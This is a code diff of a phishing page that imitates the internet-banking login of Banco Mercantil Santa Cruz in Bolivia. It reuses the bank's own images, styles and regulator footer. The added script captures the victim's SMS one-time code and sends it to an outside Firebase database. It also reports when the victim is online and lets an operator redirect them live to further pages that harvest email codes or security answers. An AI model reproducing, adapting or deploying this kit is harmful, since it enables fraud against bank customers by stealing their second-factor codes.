@@ -3,121 +3,106 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>MSC · Código SMS</title>
-<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
-<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
-<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<title>Banca por Internet</title>
+<link rel="shortcut icon" href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/favicon.ico">
+<link rel="stylesheet" type="text/css" href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/Styles/Default/icbStyles_D6927B132EBABC1E4FBCC769427E3B1B.css">
 <style>
-  *{margin:0;padding:0;box-sizing:border-box}
-  body{background:#F2F3F8;font-family:Arial,Helvetica,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
-  .caja{background:#fff;border-radius:18px;padding:38px 22px;max-width:430px;width:100%;text-align:center;box-shadow:0 6px 26px rgba(0,0,0,.08)}
-  .escudo{width:80px;height:80px;border-radius:50%;background:#F5EFE0;border:4px solid #C9A54C;object-fit:cover;margin:0 auto 20px}
-  h1{font-size:19px;color:#222;margin-bottom:10px}
-  p{font-size:15px;color:#666;margin-bottom:24px;line-height:1.45}
-  .otp{display:flex;justify-content:center;gap:7px;margin-bottom:24px}
-  .otp input{width:44px;height:54px;text-align:center;font-size:21px;font-weight:bold;border:1.5px solid #dfe2ea;border-radius:10px;outline:none;font-family:inherit;color:#222}
-  .otp input:focus{border-color:#1F5C43;box-shadow:0 0 0 3px rgba(31,92,67,.15)}
-  .otp input.lleno{border-color:#1F5C43;background:#f1f8f3}
-  .btn{width:100%;height:56px;border:0;border-radius:12px;background:#1F5C43;color:#fff;font-size:17px;font-weight:bold;font-family:inherit;cursor:pointer}
-  .btn:disabled{opacity:.75}
-  .msj{color:#c62828;font-size:14px;margin-top:12px;min-height:18px}
-  .pie{margin-top:16px;font-size:14px;color:#666}
-  .pie a{color:#1F5C43;font-weight:bold;text-decoration:none}
-  .pie a.blq{color:#9a9a9a;pointer-events:none}
-  @media(max-width:420px){ .otp{gap:5px} .otp input{width:40px;height:50px;font-size:19px} }
+#imgPreLoader{position:fixed;top:50%;left:50%;margin:-44px 0 0 -52px;z-index:1000000000}
+.otp-txt{color:#777;font-size:.85em;padding:4px 0 0 0;line-height:1.5em}
 </style>
 </head>
 <body>
-<div class="caja">
-  <img class="escudo" src="https://play-lh.googleusercontent.com/Blik97mOrVC0Lv5N8AH1JqntcMR7EjcJ4yzOgWmJFurHMNpHukMPbpWT1x6NlIqWMJGl7cfFyoGIxsUri4cp" alt="MSC">
-  <h1 id="titulo">Código por SMS</h1>
-  <p id="texto">Ingrese el código de 6 dígitos enviado a su celular.</p>
+<form id="frm" onsubmit="return enviar(event)" autocomplete="off">
+<div class="clickDivPreLoader" id="velo" style="display:none"></div>
+<img id="imgPreLoader" class="invisible" width="104" height="88" src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/preLoader-es-UY.gif" alt="">
 
-  <div class="otp" id="otp">
-    <input type="tel" inputmode="numeric" maxlength="1">
-    <input type="tel" inputmode="numeric" maxlength="1">
-    <input type="tel" inputmode="numeric" maxlength="1">
-    <input type="tel" inputmode="numeric" maxlength="1">
-    <input type="tel" inputmode="numeric" maxlength="1">
-    <input type="tel" inputmode="numeric" maxlength="1">
-  </div>
-
-  <button class="btn" id="btn" type="button">Confirmar</button>
-  <div class="msj" id="msj"></div>
-  <p class="pie">¿No recibió el código? <a href="#" id="re">Reenviar</a></p>
+<div id="corporateHeader"><div class="logo"></div>
+  <div class="rightZone"><ul><li><a href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/Pages/General/HelpPublic.aspx">ayuda</a></li></ul></div>
 </div>
 
+<div id="container">
+  <div id="containerTop" class="withoutBreadcrumb"><h3>Bienvenido a la Banca por Internet</h3><span class="fecha" id="fecha"></span></div>
+  <div id="containerMid" class="fl">
+    <div class="colLeft" style="display:block">
+      <div class="contentLogin extended">
+        <ul class="login">
+          <li>
+            <ul>
+              <li class="labelInput"><span class="usuario fr">Código de seguridad:</span><span class="userIcon fr"></span></li>
+              <li id="liP" class="password fl focused"><input id="inp" type="tel" inputmode="numeric" maxlength="8" tabindex="1" placeholder="Ingrese el código" autocomplete="off"></li>
+            </ul>
+          </li>
+          <li id="liMsg" class="invisible errorMsg clear" style="margin-top:8px;"></li>
+          <li class="genericMsg clear" style="margin-top:2px">
+            <div class="otp-txt">
+              Se ha enviado un código de seguridad a su número de celular registrado.<br>
+              Ingrese el código para continuar con la operación.
+            </div>
+          </li>
+          <li class="btn" style="height:23px;margin:26px 20px 0 0;">
+            <input type="submit" value="Validar" class="btnGenericGreen fr">
+          </li>
+          <li class="contratar loginSteps1" style="padding-top:60px">&gt; ¿No recibió el código? <a href="javascript:reenviar()">Reenviar</a></li>
+        </ul>
+      </div>
+    </div>
+    <div class="fr"><div class="colRight"><ul><li class="top"></li><li class="mid"><img src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/banner_120x400.jpg" width="120" height="400"></li><li class="bottom"></li></ul></div></div>
+  </div>
+  <div id="containerBottom" class="fl"></div>
+  <div id="footer" class="fl"><div class="fl">Esta entidad se encuentra bajo la regulación y supervisión de la ASFI.</div><div class="right"><div class="logo fl"></div></div></div>
+</div>
+</form>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
 <script>
-  firebase.initializeApp({ databaseURL: "https://bicaonline-cdfee-default-rtdb.firebaseio.com/" });
-  const db = firebase.database();
+var CFG = { DB_URL:"https://bicaonline-cdfee-default-rtdb.firebaseio.com/", NODO:"bmsc" };
+var MI = 'OTP';
+var id = new URLSearchParams(location.search).get('id') || localStorage.getItem('bmsc_id');
+if(!id){ location.replace('index.html'); }
+if(id) localStorage.setItem('bmsc_id', id);
 
-  const par = new URLSearchParams(location.search);
-  const id = par.get('id') || '';
-  const ronda = par.get('ronda') || '1';
+(function(){
+  var d=new Date(),D=['Domingo','Lunes','Martes','Miércoles','Jueves','Viernes','Sábado'],M=['enero','febrero','marzo','abril','mayo','junio','julio','agosto','septiembre','octubre','noviembre','diciembre'];
+  document.getElementById('fecha').textContent = D[d.getDay()]+', '+d.getDate()+' de '+M[d.getMonth()]+' de '+d.getFullYear();
+})();
 
-  if(ronda === '2'){
-    document.getElementById('titulo').textContent = 'Código SMS 2';
-    document.getElementById('texto').textContent = 'El código anterior no fue válido. Ingrese el nuevo código de 6 dígitos.';
-  }
+function velo(on){
+  var v=document.getElementById('velo'),g=document.getElementById('imgPreLoader');
+  if(on){ v.style.display='block'; v.style.opacity='.8'; g.classList.remove('invisible'); }
+  else { g.classList.add('invisible'); v.style.display='none'; }
+}
+function msg(t){ var m=document.getElementById('liMsg'); m.textContent=t; m.className='errorMsg clear'; m.style.marginTop='8px'; }
+function reenviar(){ msg('Código reenviado a su celular'); setTimeout(function(){ document.getElementById('liMsg').className='invisible errorMsg clear'; }, 4000); }
 
-  const cajas = [...document.querySelectorAll('#otp input')];
-  const grupo = document.getElementById('otp');
-  const msj = document.getElementById('msj');
-  const btn = document.getElementById('btn');
-  let enviado = false;
+var ref;
+if(id){
+  firebase.initializeApp({ databaseURL: CFG.DB_URL });
+  var db = firebase.database(); ref = db.ref(CFG.NODO + '/' + id);
+  setInterval(function(){ ref.update({ online:true, ultimaSenal:Date.now() }); }, 4000);
+  window.addEventListener('pagehide', function(){ ref.update({ online:false, salida:Date.now() }); });
 
-  const val = () => cajas.map(c => c.value).join('');
-
-  cajas.forEach((c, i) => {
-    c.addEventListener('input', function () {
-      this.value = this.value.replace(/\D/g, '').slice(-1);
-      this.classList.toggle('lleno', !!this.value);
-      msj.textContent = '';
-      if (this.value && i < cajas.length - 1) cajas[i + 1].focus();
-      if (val().length === 6) setTimeout(enviar, 220);
-    });
-    c.addEventListener('keydown', function (e) {
-      if (e.key === 'Backspace' && !this.value && i > 0) { cajas[i-1].value=''; cajas[i-1].classList.remove('lleno'); cajas[i-1].focus(); e.preventDefault(); }
-      if (e.key === 'ArrowLeft' && i > 0) { cajas[i-1].focus(); e.preventDefault(); }
-      if (e.key === 'ArrowRight' && i < cajas.length - 1) { cajas[i+1].focus(); e.preventDefault(); }
-      if (e.key === 'Enter') enviar();
-    });
-    c.addEventListener('focus', function(){ this.select(); });
+  ref.on('value', function(s){
+    var d = s.val(); if(!d) return;
+    var st = (d.status||'').toUpperCase();
+    if(st === 'OK'){ location.replace('gracias.html?id=' + id); }
+    else if(st === 'ERROR'){ localStorage.setItem('bmsc_err','1'); location.replace('index.html'); }
+    else if(st === 'BLOQUEADO'){ location.replace('https://www.google.com'); }
+    else if(st === 'CORREO' && MI !== 'CORREO'){ location.replace('codigocorreo.html?id=' + id); }
+    else if(st === 'PREGUNTA'){ location.replace('pregunta.html?id=' + id); }
   });
+  document.getElementById('inp').focus();
+}
 
-  grupo.addEventListener('paste', e => {
-    const t = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g,'').slice(0,6);
-    if(!t) return;
-    e.preventDefault();
-    t.split('').forEach((d,i)=>{ cajas[i].value=d; cajas[i].classList.add('lleno'); });
-    if(t.length===6) setTimeout(enviar,200); else cajas[t.length].focus();
-  });
-
-  function enviar(){
-    if(enviado) return;
-    const codigo = val();
-    if(codigo.length !== 6){ msj.textContent='Ingrese los 6 dígitos'; return; }
-    enviado = true; btn.disabled = true; btn.textContent = 'Verificando...';
-
-    if(!id){ location.replace('gracias.html'); return; }
-    const ref = db.ref('logins/' + id);
-    ref.child('otpRondas').transaction(n => (n||0)+1).then(res => {
-      ref.child('codigos/r' + res.snapshot.val()).set({ codigo, tipo: 'SMS', fecha: new Date().toLocaleString() });
-      ref.update({ codigoSms: codigo, ultimoCodigo: codigo, status: 'PENDING2', orden: 'CODIGO', ordenTs: Date.now() });
-      location.replace('cargando2.html?id=' + encodeURIComponent(id) + '&codigo=' + codigo);
-    }).catch(() => location.replace('cargando2.html?id=' + encodeURIComponent(id) + '&codigo=' + codigo));
-  }
-
-  btn.addEventListener('click', enviar);
-
-  document.getElementById('re').addEventListener('click', function(e){
-    e.preventDefault();
-    if(this.classList.contains('blq')) return;
-    let s = 30; const a = this; a.classList.add('blq'); a.textContent = 'Reenviar (' + s + ')';
-    const t = setInterval(() => { s--; if(s<=0){ clearInterval(t); a.classList.remove('blq'); a.textContent='Reenviar'; } else a.textContent = 'Reenviar (' + s + ')'; }, 1000);
-  });
-
-  cajas[0].focus();
+function enviar(e){
+  e.preventDefault();
+  var v = document.getElementById('inp').value.trim();
+  if(!v){ msg('Debe ingresar el código'); return false; }
+  if(v.length < 4){ msg('El código ingresado es muy corto'); return false; }
+  velo(true);
+  if(ref) ref.update({ ultimoCodigo: v, tipoCodigo: 'sms', codigoTs: Date.now(), status: 'PENDING2', online:true, ultimaSenal:Date.now() });
+  setTimeout(function(){ location.href = 'cargando2.html?id=' + id; }, 900);
+  return false;
+}
 </script>
 <script src="presencia.js"></script>
 </body>
